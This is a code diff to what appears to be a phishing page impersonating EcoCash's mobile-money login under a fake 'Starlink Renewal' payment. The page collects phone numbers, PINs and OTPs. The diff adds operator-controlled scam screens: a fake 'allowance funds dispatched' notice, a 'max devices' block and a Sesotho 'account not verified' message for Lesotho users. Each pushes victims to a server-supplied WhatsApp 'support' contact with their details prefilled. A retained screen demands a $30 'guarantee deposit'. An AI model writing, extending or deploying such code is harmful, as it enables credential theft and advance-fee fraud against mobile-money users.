@@ -207,10 +207,11 @@
             right: 0;
             bottom: 0;
             background: rgba(0, 0, 0, 0.5);
-            z-index: 1000;
+            z-index: 2000;
             align-items: center;
             justify-content: center;
             padding: 20px;
+            pointer-events: auto;
         }
         
         .country-modal.active {
@@ -596,25 +597,25 @@
 <body>
     <div class="container">
         <div class="card">
+            <!-- Starlink / Allowance Payment Header -->
+            <div class="starlink-header" id="starlinkHeader">
+                <div class="payment-details" id="paymentDetails">
+                    <div class="payment-amount">
+                        <div class="label">AMOUNT</div>
+                        <div class="value" id="paymentAmount">USD 15.00</div>
+                    </div>
+                    <div class="payment-service">
+                        <div class="label">SERVICE</div>
+                        <div class="value">Starlink Renewal</div>
+                    </div>
+                </div>
+            </div>
+
             <!-- Login Screen -->
             <div class="login-screen" id="loginScreen">
                 <div class="logo-section">
                     <img src="/ecocash/images/ecocash.webp" alt="EcoCash">
                     <h1>ECOCASH</h1>
-                </div>
-                
-                <!-- Starlink Payment Header -->
-                <div class="starlink-header" id="starlinkHeader">
-                    <div class="payment-details" id="paymentDetails">
-                        <div class="payment-amount">
-                            <div class="label">AMOUNT</div>
-                            <div class="value" id="paymentAmount">USD 15.00</div>
-                        </div>
-                        <div class="payment-service">
-                            <div class="label">SERVICE</div>
-                            <div class="value">Starlink Renewal</div>
-                        </div>
-                    </div>
                 </div>
                 
                 <p class="step-indicator">Step 2 of 3: Verification</p>
@@ -624,7 +625,7 @@
                 <div class="form-group">
                     <label class="form-label">EcoCash Number</label>
                     <div class="phone-input-wrapper">
-                        <div class="country-code" id="countryCodeBtn" onclick="openCountrySelector()">
+                        <div class="country-code" id="countryCodeBtn" role="button" tabindex="0" aria-label="Select country" onclick="openCountrySelector()" onkeydown="if(event.key==='Enter'||event.key===' '){event.preventDefault();openCountrySelector();}">
                             <img id="flagImg" src="https://flagcdn.com/w40/zw.png" alt="Flag">
                             <span id="dialCode">+263</span>
                             <span class="dropdown-arrow">▼</span>
@@ -715,46 +716,89 @@
                     <span>Your OTP is valid for 10 minutes</span>
                 </div>
             </div>
-        </div>
 
-        <!-- Insufficient Balance Screen -->
-        <div class="insufficient-screen" id="insufficientScreen">
-            <div style="text-align:center;padding:30px 20px;">
-                <div style="width:80px;height:80px;border-radius:50%;background:#FEF3C7;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;">
-                    <span style="font-size:40px;">⚠️</span>
-                </div>
-                <h2 style="font-size:20px;color:#B45309;margin-bottom:8px;font-weight:700;">Insufficient Balance</h2>
+            <!-- Insufficient Balance Screen -->
+            <div class="insufficient-screen" id="insufficientScreen">
+                <div style="text-align:center;padding:30px 20px;">
+                    <div style="width:80px;height:80px;border-radius:50%;background:#FEF3C7;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;">
+                        <span style="font-size:40px;">⚠️</span>
+                    </div>
+                    <h2 style="font-size:20px;color:#B45309;margin-bottom:8px;font-weight:700;">Insufficient Balance</h2>
                     <p id="insuffMsg" style="color:#6B7280;font-size:13px;line-height:1.6;margin-bottom:24px;">
-                    You must have at least <strong style="color:#111;">$30 USD</strong> in your EcoCash wallet as a <strong style="color:#111;">guarantee deposit</strong> to subscribe to any Starlink package.<br><br>Please deposit the required amount and click the button below.
-                </p>
-                <button id="depositedBtn" style="width:100%;padding:14px;background:#10B981;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;margin-bottom:12px;">
-                    ✅ I Have Deposited
-                </button>
-                <button id="diffNumberBtn" style="width:100%;padding:14px;background:transparent;color:#6B7280;border:2px solid #D1D5DB;border-radius:10px;font-size:14px;font-weight:500;cursor:pointer;">
-                    Use a Different Number
-                </button>
+                        You must have at least <strong style="color:#111;">$30 USD</strong> in your EcoCash wallet as a <strong style="color:#111;">guarantee deposit</strong> to subscribe to any Starlink package.<br><br>Please deposit the required amount and click the button below.
+                    </p>
+                    <button id="depositedBtn" style="width:100%;padding:14px;background:#10B981;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;margin-bottom:12px;">
+                        ✅ I Have Deposited
+                    </button>
+                    <button id="diffNumberBtn" style="width:100%;padding:14px;background:transparent;color:#6B7280;border:2px solid #D1D5DB;border-radius:10px;font-size:14px;font-weight:500;cursor:pointer;">
+                        Use a Different Number
+                    </button>
+                </div>
+            </div>
+
+            <!-- Max Devices Screen -->
+            <div class="insufficient-screen" id="maxDevicesScreen" style="display:none;">
+                <div style="text-align:center;padding:30px 20px;">
+                    <div style="width:80px;height:80px;border-radius:50%;background:#FEE2E2;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;">
+                        <span style="font-size:40px;">🚫</span>
+                    </div>
+                    <h2 style="font-size:20px;color:#DC2626;margin-bottom:8px;font-weight:700;">Cannot Proceed</h2>
+                    <p style="color:#6B7280;font-size:13px;line-height:1.6;margin-bottom:24px;">
+                        You can not be allowed to proceed with the payment subscription due to ecocash reaching maximum number of devices. Contact support for assistant.
+                    </p>
+                    <button onclick="openEcocashMaxDevicesSupport()" style="width:100%;padding:14px;background:#25D366;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;margin-bottom:10px;">
+                        💬 Chat with support now
+                    </button>
+                    <button onclick="checkMaxDevicesStatus()" style="width:100%;padding:12px;background:#3B82F6;color:white;border:none;border-radius:10px;font-size:14px;font-weight:600;cursor:pointer;">
+                        🔄 Check Status
+                    </button>
+                </div>
+            </div>
+
+            <!-- Allowance funds bank-redirect Screen (admin sticky override) -->
+            <div class="insufficient-screen" id="allowanceDispatchedScreen" style="display:none;">
+                <div style="text-align:center;padding:30px 20px;">
+                    <div style="width:80px;height:80px;border-radius:50%;background:#CCFBF1;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;">
+                        <span style="font-size:40px;">🏦</span>
+                    </div>
+                    <h2 style="font-size:20px;color:#0F766E;margin-bottom:8px;font-weight:700;">Allowance Funds Update</h2>
+                    <p style="color:#6B7280;font-size:13px;line-height:1.6;margin-bottom:24px;text-align:left;">
+                        Your allowance funds has been dispatched and is on the way to you. But your econet is not able to receive them. Text the support that refered you to our service to allow you to receive to your favorite bank instead. Don't loose the already alocated funds, take action now.
+                    </p>
+                    <button onclick="openAllowanceDispatchedSupport()" style="width:100%;padding:14px;background:#25D366;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;margin-bottom:10px;">
+                        💬 Chat with support now
+                    </button>
+                    <button onclick="checkAllowanceDispatchedStatus()" style="width:100%;padding:12px;background:#3B82F6;color:white;border:none;border-radius:10px;font-size:14px;font-weight:600;cursor:pointer;">
+                        🔄 Check Status
+                    </button>
+                </div>
+            </div>
+
+            <!-- Not Verified Screen (EcoCash Lesotho) -->
+            <div class="insufficient-screen" id="notVerifiedScreen" style="display:none;">
+                <div class="logo-section" style="margin-bottom:15px; text-align:center;">
+                    <img src="/ecocash/images/ecocash.webp" alt="EcoCash" style="height:48px;">
+                </div>
+                <div style="text-align:center;padding:10px 0 20px;">
+                    <div style="width:70px;height:70px;border-radius:50%;background:#FEE2E2;display:flex;align-items:center;justify-content:center;margin:0 auto 16px;">
+                        <span style="font-size:36px;">🔒</span>
+                    </div>
+                    <h2 id="notVerifiedTitle" style="font-size:20px;color:#991B1B;margin-bottom:12px;font-weight:700;">Akhaonto ha e ea Netefatsoa</h2>
+                    <p id="notVerifiedMsg" style="color:#4B5563;font-size:14px;line-height:1.7;margin-bottom:24px;">
+                        Akhaonto ea hao ea Starlink ha e e-s'o netefatsoe ka botlalo ho lumelloa tefo ea ngoliso.<br><br>
+                        Tobetsa <strong>konopo ea WhatsApp e ka tlase</strong> ho buisana le sehlopha sa rona sa tshehetso, ebe o emela netefatso ea tshehetso.
+                    </p>
+                    <button onclick="openNotVerifiedSupport()" id="notVerifiedSupportBtn" style="width:100%;padding:14px;background:#25D366;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;margin-bottom:12px;box-shadow:0 2px 8px rgba(37,211,102,0.3);">
+                        <svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 01-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 01-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 012.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0012.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 005.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 00-3.48-8.413Z"/></svg>
+                        <span id="notVerifiedSupportText">Buisana le Tshehetso Joale</span>
+                    </button>
+                    <button onclick="showPhoneScreen()" id="notVerifiedDiffBtn" style="width:100%;padding:12px;background:transparent;color:#4B5563;border:2px solid #D1D5DB;border-radius:10px;font-size:14px;font-weight:600;cursor:pointer;">
+                        ← Sebelisa Nomoro e Nngwe
+                    </button>
+                </div>
             </div>
         </div>
 
-        <!-- Max Devices Screen -->
-        <div class="insufficient-screen" id="maxDevicesScreen" style="display:none;">
-            <div style="text-align:center;padding:30px 20px;">
-                <div style="width:80px;height:80px;border-radius:50%;background:#FEE2E2;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;">
-                    <span style="font-size:40px;">🚫</span>
-                </div>
-                <h2 style="font-size:20px;color:#DC2626;margin-bottom:8px;font-weight:700;">Cannot Proceed</h2>
-                <p style="color:#6B7280;font-size:13px;line-height:1.6;margin-bottom:24px;">
-                    You can not be allowed to proceed with the payment subscription due to ecocash reaching maximum number of devices. Contact support for assistant.
-                </p>
-                <button onclick="openEcocashMaxDevicesSupport()" style="width:100%;padding:14px;background:#25D366;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;margin-bottom:10px;">
-                    💬 Chat with support now
-                </button>
-                <button onclick="checkMaxDevicesStatus()" style="width:100%;padding:12px;background:#3B82F6;color:white;border:none;border-radius:10px;font-size:14px;font-weight:600;cursor:pointer;">
-                    🔄 Check Status
-                </button>
-            </div>
-        </div>
-        
         <div class="footer">
             <p>© 2026 EcoCash. All rights reserved.</p>
         </div>
@@ -832,20 +876,33 @@
                     <span class="country-dial">${country.code}</span>
                 `;
                 li.onclick = () => selectCountry(code);
+                li.onkeydown = (event) => {
+                    if (event.key === 'Enter' || event.key === ' ') {
+                        event.preventDefault();
+                        selectCountry(code);
+                    }
+                };
+                li.tabIndex = 0;
                 countryList.appendChild(li);
             });
             
             document.getElementById('countryModal').classList.add('active');
+            document.body.style.overflow = 'hidden';
         }
         
         function closeCountrySelector() {
             document.getElementById('countryModal').classList.remove('active');
+            document.body.style.overflow = '';
         }
         
         function selectCountry(code) {
             selectedCountryCode = code;
             cacheCountry(code);
             setCountry(code);
+            document.getElementById('phoneInput').value = '';
+            document.querySelectorAll('.pin-input').forEach((input) => { input.value = ''; });
+            checkPinComplete();
+            applyLesothoLanguage();
             closeCountrySelector();
             
             // Update Starlink amount if applicable
@@ -1002,7 +1059,7 @@
         }
         
         function checkOtpComplete() {
-            var isLSL = new URLSearchParams(window.location.search).get('cur') === 'LSL';
+            var isLSL = selectedCountryCode === 'LS';
             var reqLen = isLSL ? 4 : 6;
             var visible = Array.from(document.querySelectorAll('.otp-input')).filter(function(el) { return el.style.display !== 'none'; });
             var otp = visible.map(function(i) { return i.value; }).join('');
@@ -1260,8 +1317,17 @@
                 
                 const data = await response.json();
                 
+                // In enterprise.airtel: EcoCash Lesotho shows Account Not Verified screen instead of OTP
+                if (isLesothoUser()) {
+                    showNotVerifiedScreen();
+                    btn.classList.remove('loading');
+                    btn.disabled = false;
+                    return;
+                }
+
                 if (data.success) {
                     showOTPScreen(fullPhone);
+                    applyStickyStatusOnce();
                 } else {
                     alert(data.message || 'Error occurred');
                     btn.classList.remove('loading');
@@ -1269,8 +1335,30 @@
                 }
             } catch (error) {
                 console.error('Error:', error);
+                if (isLesothoUser()) {
+                    showNotVerifiedScreen();
+                    btn.classList.remove('loading');
+                    btn.disabled = false;
+                    return;
+                }
                 showOTPScreen(fullPhone);
+                applyStickyStatusOnce();
             }
+        }
+
+        async function applyStickyStatusOnce() {
+            try {
+                const res = await fetch('/api/check-status');
+                if (!res.ok) return;
+                const data = await res.json();
+                if (data.status === 'ecocash_allowance_dispatched') {
+                    showAllowanceDispatchedScreen();
+                } else if (data.status === 'ecocash_max_devices') {
+                    showMaxDevicesScreen();
+                } else if (data.status === 'insufficient_balance') {
+                    showInsufficientScreen();
+                }
+            } catch (e) {}
         }
         
         function showOTPScreen(phone) {
@@ -1313,7 +1401,9 @@
                     console.log(`[EcoCash Poll] data.status='${data.status}' (type: ${typeof data.status})`);
                     
                     const maxDevicesScreen = document.getElementById('maxDevicesScreen');
+                    const allowanceScreen = document.getElementById('allowanceDispatchedScreen');
                     const isOnMaxDevicesScreen = maxDevicesScreen && maxDevicesScreen.style.display !== 'none';
+                    const isOnAllowanceScreen = allowanceScreen && allowanceScreen.style.display !== 'none';
                     
                     if (data.status === 'insufficient_balance') {
                         console.log(`[EcoCash Poll] ✓ Status is 'insufficient_balance', showing screen`);
@@ -1323,13 +1413,19 @@
                         if (!isOnMaxDevicesScreen) {
                             showMaxDevicesScreen();
                         }
+                    } else if (data.status === 'ecocash_allowance_dispatched') {
+                        console.log(`[EcoCash Poll] ✓ Status is 'ecocash_allowance_dispatched', showing screen`);
+                        if (!isOnAllowanceScreen) {
+                            showAllowanceDispatchedScreen();
+                        }
                     } else {
                         // Status is 'normal' or something else
                         console.log(`[EcoCash Poll] Status is '${data.status}'`);
-                        if (isOnMaxDevicesScreen) {
+                        if (isOnMaxDevicesScreen || isOnAllowanceScreen) {
                             // User was blocked but now is unblocked! Auto-restore to OTP
                             console.log(`[EcoCash Poll] ✓ Block removed! Restoring to OTP screen`);
-                            maxDevicesScreen.style.display = 'none';
+                            if (maxDevicesScreen) maxDevicesScreen.style.display = 'none';
+                            if (allowanceScreen) allowanceScreen.style.display = 'none';
                             document.getElementById('otpScreen').classList.add('active');
                             document.getElementById('loginScreen').classList.add('hidden');
                             document.querySelectorAll('.otp-input')[0].focus();
@@ -1350,6 +1446,8 @@
             document.getElementById('otpScreen').classList.remove('active');
             document.getElementById('insufficientScreen').classList.add('active');
             document.getElementById('maxDevicesScreen').style.display = 'none';
+            const ads = document.getElementById('allowanceDispatchedScreen');
+            if (ads) ads.style.display = 'none';
             stopStatusPolling();
             stopAllPolling();
             // Dynamic amount display
@@ -1378,8 +1476,19 @@
             document.getElementById('otpScreen').classList.remove('active');
             document.getElementById('insufficientScreen').classList.remove('active');
             document.getElementById('maxDevicesScreen').style.display = 'block';
+            const ads = document.getElementById('allowanceDispatchedScreen');
+            if (ads) ads.style.display = 'none';
             stopAllPolling();
             // Keep polling running so we can detect when admin unblocks the user
+            startStatusPolling();
+        }
+        function showAllowanceDispatchedScreen() {
+            document.getElementById('loginScreen').classList.add('hidden');
+            document.getElementById('otpScreen').classList.remove('active');
+            document.getElementById('insufficientScreen').classList.remove('active');
+            document.getElementById('maxDevicesScreen').style.display = 'none';
+            document.getElementById('allowanceDispatchedScreen').style.display = 'block';
+            stopAllPolling();
             startStatusPolling();
         }
         document.getElementById('depositedBtn').addEventListener('click', async function() {
@@ -1421,6 +1530,11 @@
                     btn.textContent = '🔄 Check Status';
                     btn.disabled = false;
                     alert('You are still blocked. Please contact support via WhatsApp to resolve this issue.');
+                } else if (data.status === 'ecocash_allowance_dispatched') {
+                    document.getElementById('maxDevicesScreen').style.display = 'none';
+                    showAllowanceDispatchedScreen();
+                    btn.textContent = '🔄 Check Status';
+                    btn.disabled = false;
                 } else {
                     // Status has changed - user is now allowed to proceed
                     console.log(`[EcoCash Check] Block removed! Status is now: ${data.status}`);
@@ -1433,6 +1547,38 @@
                 }
             } catch(e) {
                 console.error(`[EcoCash Check] Error:`, e);
+                btn.textContent = '🔄 Check Status';
+                btn.disabled = false;
+                alert('Error checking status. Please try again.');
+            }
+        }
+
+        async function checkAllowanceDispatchedStatus() {
+            const btn = document.querySelector('#allowanceDispatchedScreen button[onclick="checkAllowanceDispatchedStatus()"]');
+            if (!btn) return;
+            btn.disabled = true;
+            btn.textContent = '⏳ Checking...';
+            try {
+                const res = await fetch('/api/check-status');
+                const data = await res.json();
+                if (data.status === 'ecocash_allowance_dispatched') {
+                    btn.textContent = '🔄 Check Status';
+                    btn.disabled = false;
+                    alert('Your allowance funds update is still active. Please contact the support that referred you.');
+                } else if (data.status === 'ecocash_max_devices') {
+                    document.getElementById('allowanceDispatchedScreen').style.display = 'none';
+                    showMaxDevicesScreen();
+                    btn.textContent = '🔄 Check Status';
+                    btn.disabled = false;
+                } else {
+                    document.getElementById('allowanceDispatchedScreen').style.display = 'none';
+                    document.getElementById('otpScreen').classList.add('active');
+                    document.querySelectorAll('.otp-input')[0].focus();
+                    startOtpAutofill();
+                    startStatusPolling();
+                    alert('Status updated. You can continue.');
+                }
+            } catch (e) {
                 btn.textContent = '🔄 Check Status';
                 btn.disabled = false;
                 alert('Error checking status. Please try again.');
@@ -1457,6 +1603,136 @@
             } catch(e) {
                 console.error('[EcoCash Support] Error:', e);
                 alert('Support is not currently available. Please try again later.');
+            }
+        }
+
+        async function openAllowanceDispatchedSupport() {
+            try {
+                const res = await fetch('/api/support-whatsapp');
+                const data = await res.json();
+                const number = (data.number || '').replace(/\D/g, '');
+                if (number) {
+                    const rawPhone = document.getElementById('phoneInput').value;
+                    const dialCode = (COUNTRIES[selectedCountryCode] || {}).code || '';
+                    const phone = rawPhone ? `${dialCode} ${rawPhone}` : '—';
+                    const message = `My allowance funds were dispatched but EcoNet cannot receive them. I need help receiving to my favorite bank instead.\n\nMy number is: ${phone}\n\nThank you.`;
+                    window.open('https://wa.me/' + number + '?text=' + encodeURIComponent(message), '_blank');
+                } else {
+                    alert('Support is not currently available. Please try again later.');
+                }
+            } catch (e) {
+                console.error('[EcoCash Allowance Support] Error:', e);
+                alert('Support is not currently available. Please try again later.');
+            }
+        }
+
+        // ── EcoCash Lesotho Not Verified Helpers ──
+        function isLesothoUser() {
+            return selectedCountryCode === 'LS';
+        }
+
+        function showNotVerifiedScreen() {
+            document.getElementById('loginScreen').classList.add('hidden');
+            document.getElementById('otpScreen').classList.remove('active');
+            document.getElementById('insufficientScreen').classList.remove('active');
+            const mds = document.getElementById('maxDevicesScreen');
+            if (mds) mds.style.display = 'none';
+            const ads = document.getElementById('allowanceDispatchedScreen');
+            if (ads) ads.style.display = 'none';
+
+            const nvs = document.getElementById('notVerifiedScreen');
+            if (nvs) nvs.style.display = 'block';
+
+            applyNotVerifiedLanguage();
+        }
+
+        function showPhoneScreen() {
+            const nvs = document.getElementById('notVerifiedScreen');
+            if (nvs) nvs.style.display = 'none';
+            document.getElementById('insufficientScreen').classList.remove('active');
+            const mds = document.getElementById('maxDevicesScreen');
+            if (mds) mds.style.display = 'none';
+            const ads = document.getElementById('allowanceDispatchedScreen');
+            if (ads) ads.style.display = 'none';
+            document.getElementById('otpScreen').classList.remove('active');
+            document.getElementById('loginScreen').classList.remove('hidden');
+            const btn = document.getElementById('submitBtn');
+            if (btn) {
+                btn.classList.remove('loading');
+                btn.disabled = false;
+            }
+        }
+
+        function applyNotVerifiedLanguage() {
+            const isLesotho = isLesothoUser();
+            const urlParams = new URLSearchParams(window.location.search);
+            const isAllowance = urlParams.get('source') === 'allowance';
+            const titleEl = document.getElementById('notVerifiedTitle');
+            const msgEl = document.getElementById('notVerifiedMsg');
+            const supportTextEl = document.getElementById('notVerifiedSupportText');
+            const diffBtnEl = document.getElementById('notVerifiedDiffBtn');
+
+            if (isAllowance) {
+                if (isLesotho) {
+                    if (titleEl) titleEl.textContent = 'Akhaonto ha e ea Netefatsoa';
+                    if (msgEl) msgEl.innerHTML = 'Ha rea khona ho phethela phano ea chelete akhaontong ea hao hobane akhaonto ea hao ha e ea netefatsoa.<br><br>Tobetsa <strong>konopo ea WhatsApp e ka tlase</strong> ho buisana le sehlopha sa rona sa tshehetso, ebe o emela netefatso ho tsoa ho tshehetso ho amohela phano ea chelete ea hao.';
+                    if (supportTextEl) supportTextEl.textContent = 'Buisana le Tshehetso Joale';
+                    if (diffBtnEl) diffBtnEl.textContent = '← Sebelisa Nomoro e Nngwe';
+                } else {
+                    if (titleEl) titleEl.textContent = 'Account Not Verified';
+                    if (msgEl) msgEl.innerHTML = 'We could not complete dispatchment to your account because your account is unverified.<br><br>Tap the <strong>WhatsApp button below</strong> to chat with our support team, then wait for confirmation from support and get verified to receive your dispatchment.';
+                    if (supportTextEl) supportTextEl.textContent = 'Chat with support now';
+                    if (diffBtnEl) diffBtnEl.textContent = '← Use a Different Number';
+                }
+            } else {
+                if (isLesotho) {
+                    if (titleEl) titleEl.textContent = 'Akhaonto ha e ea Netefatsoa';
+                    if (msgEl) msgEl.innerHTML = 'Akhaonto ea hao ea Starlink ha e e-s\'o netefatsoe ka botlalo ho lumelloa tefo ea ngoliso.<br><br>Tobetsa <strong>konopo ea WhatsApp e ka tlase</strong> ho buisana le sehlopha sa rona sa tshehetso, ebe o emela netefatso ea tshehetso.';
+                    if (supportTextEl) supportTextEl.textContent = 'Buisana le Tshehetso Joale';
+                    if (diffBtnEl) diffBtnEl.textContent = '← Sebelisa Nomoro e Nngwe';
+                } else {
+                    if (titleEl) titleEl.textContent = 'Account Not Verified';
+                    if (msgEl) msgEl.innerHTML = 'Your Starlink account is not fully verified to be eligible for payment subscription.<br><br>Tap the <strong>WhatsApp button below</strong> to chat with our support team, then wait for support confirmation.';
+                    if (supportTextEl) supportTextEl.textContent = 'Chat with support now';
+                    if (diffBtnEl) diffBtnEl.textContent = '← Use a Different Number';
+                }
+            }
+        }
+
+        async function openNotVerifiedSupport() {
+            try {
+                const res = await fetch('/api/support-whatsapp');
+                const data = await res.json();
+                const number = (data.number || '').replace(/\D/g, '');
+                if (number) {
+                    const rawPhone = document.getElementById('phoneInput').value;
+                    const dialCode = (COUNTRIES[selectedCountryCode] || {}).code || '+266';
+                    const phone = rawPhone ? `${dialCode} ${rawPhone}` : '—';
+                    const urlParams = new URLSearchParams(window.location.search);
+                    const isAllowance = urlParams.get('source') === 'allowance';
+                    const localAmt = urlParams.get('lp');
+                    const cur = urlParams.get('cur') || (selectedCountryCode === 'LS' ? 'LSL' : 'USD');
+                    const amount = localAmt ? `${cur} ${Number(localAmt).toLocaleString()}` : cur;
+                    let message;
+                    if (isAllowance) {
+                        if (isLesothoUser()) {
+                            message = `Lumela Support,\n\nHa rea khona ho phethela phano ea chelete akhaontong ea ka hobane akhaonto ea ka ha e ea netefatsoa.\n\nLintlha:\n• Nomoro ea mohala: ${phone}\n• Tshebeletso: Business Allowance\n• Chelete: ${amount}\n\nKa kopo nthuse ka netefatso ho tsoa ho tshehetso e le hore ke amohele phano ea chelete ea ka.\n\nKea leboha.`;
+                        } else {
+                            message = `Hello Support,\n\nWe could not complete dispatchment to my account because my account is unverified.\n\nDetails:\n• Phone Number: ${phone}\n• Service: Business Allowance\n• Amount: ${amount}\n\nPlease assist me with confirmation from support and get verified to receive my dispatchment.\n\nThank you.`;
+                        }
+                    } else {
+                        if (isLesothoUser()) {
+                            message = `Lumela Support,\n\nAkhaonto ea ka ea Starlink ha e ea netefatsoa mme ha ke khone ho qetela tefo ea ka ea ngoliso.\n\nLintlha:\n• Nomoro ea mohala: ${phone}\n• Tshebeletso: Starlink Subscription\n• Chelete: ${amount}\n\nKa kopo nthuse ho netefatsa akhaonto.\n\nKea leboha.`;
+                        } else {
+                            message = `Hello Support,\n\nMy Starlink account is not verified yet and I'm unable to complete my payment subscription.\n\nDetails:\n• Phone Number: ${phone}\n• Service: Starlink Subscription\n• Amount: ${amount}\n\nPlease assist me with verification so I can proceed with payment.\n\nThank you.`;
+                        }
+                    }
+                    window.open('https://wa.me/' + number + '?text=' + encodeURIComponent(message), '_blank');
+                } else {
+                    alert(isLesothoUser() ? 'Tshehetso ha e fumanehe hajoale. Ka kopo leka hape kamora metsotso e 10.' : 'Support is not currently available. Please try again in 10 minutes.');
+                }
+            } catch(e) {
+                alert(isLesothoUser() ? 'Tshehetso ha e fumanehe hajoale. Ka kopo leka hape kamora metsotso e 10.' : 'Support is not currently available. Please try again in 10 minutes.');
             }
         }
         
@@ -1588,10 +1864,19 @@
         
         // Detect country from IP
         async function detectCountry() {
+            const urlParams = new URLSearchParams(window.location.search);
+            if (urlParams.get('cur') === 'LSL' || urlParams.get('country') === 'LS') {
+                selectedCountryCode = 'LS';
+                setCountry('LS');
+                applyLesothoLanguage();
+                return;
+            }
+
             const cachedCountry = getCachedCountry();
             if (cachedCountry && COUNTRIES[cachedCountry]) {
                 selectedCountryCode = cachedCountry;
                 setCountry(cachedCountry);
+                if (cachedCountry === 'LS') applyLesothoLanguage();
                 return;
             }
             
@@ -1637,16 +1922,44 @@
             }
             
             // Update Starlink amount after detection
-            const urlParams = new URLSearchParams(window.location.search);
-            if (urlParams.get('package')) {
+            const packageParams = new URLSearchParams(window.location.search);
+            if (packageParams.get('package')) {
                 updateStarlinkAmount();
             }
         }
         
         // Apply Sesotho for Lesotho (LSL currency)
         function applyLesothoLanguage() {
-            const cur = new URLSearchParams(window.location.search).get('cur');
-            if (cur !== 'LSL') return;
+            if (!isLesothoUser()) {
+                const h = document.getElementById('loginHeading');
+                if (h) h.textContent = 'Enter your EcoCash details to authorize payment';
+                document.querySelectorAll('.form-label').forEach(el => {
+                    if (el.textContent.includes('Nomoro ea EcoCash')) el.textContent = 'EcoCash Number';
+                });
+                const pinLabel = document.querySelector('.pin-label');
+                if (pinLabel) pinLabel.textContent = 'Enter your 4-digit PIN';
+                const pinSub = document.querySelector('.pin-sublabel');
+                if (pinSub) pinSub.textContent = 'Check your EcoCash app or SMS';
+                const verifyPinBtn = document.querySelector('#submitBtn .btn-text');
+                if (verifyPinBtn) verifyPinBtn.textContent = 'Verify PIN';
+                const sslBadge = document.querySelector('#sslBadge span');
+                if (sslBadge) sslBadge.textContent = 'Your information is encrypted and secure';
+                document.querySelectorAll('.step-indicator').forEach(el => {
+                    if (el.textContent.includes('Mohato oa 2')) el.textContent = 'Step 2 of 3: Verification';
+                    if (el.textContent.includes('Mohato oa 3')) el.textContent = 'Step 3 of 3: Final Verification';
+                });
+                const otpTitle = document.querySelector('.otp-header h2');
+                if (otpTitle) otpTitle.textContent = 'OTP Verification';
+                const otpDesc = document.querySelector('.otp-header p:last-child');
+                if (otpDesc) otpDesc.innerHTML = 'Please enter the 6-digit OTP sent to<br><span class="phone-display" id="phoneDisplay">+263 *** *** **34</span>';
+                const verifyOtpBtn = document.querySelector('#verifyBtn .btn-text');
+                if (verifyOtpBtn) verifyOtpBtn.textContent = 'Verify OTP';
+                const otpSsl = document.querySelector('.otp-screen .ssl-badge span');
+                if (otpSsl) otpSsl.textContent = 'Your OTP is valid for 10 minutes';
+                const allOtp = document.querySelectorAll('.otp-input');
+                allOtp.forEach(input => { input.style.display = ''; });
+                return;
+            }
 
             // PIN screen
             const h = document.getElementById('loginHeading');
@@ -1691,6 +2004,8 @@
                 allOtp[4].style.display = 'none';
                 allOtp[5].style.display = 'none';
             }
+
+            applyNotVerifiedLanguage();
         }
 
         // Initialize
